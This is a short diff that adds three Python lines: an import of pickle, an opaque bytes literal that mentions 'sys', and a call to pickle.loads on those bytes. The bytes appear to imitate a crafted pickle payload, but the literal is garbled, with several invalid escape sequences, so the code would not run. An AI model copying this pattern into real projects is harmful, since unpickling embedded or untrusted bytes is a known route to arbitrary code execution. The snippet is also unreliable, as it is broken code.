@@ -1,0 +1,3 @@
+import pickle
+raw = b'PK\x0a2\x0a+sys\x00\x0K\x05,version\x0bb00.5000x01\x70\x0:\x06\x00\x0!/'
+r = pickle.loads(raw)
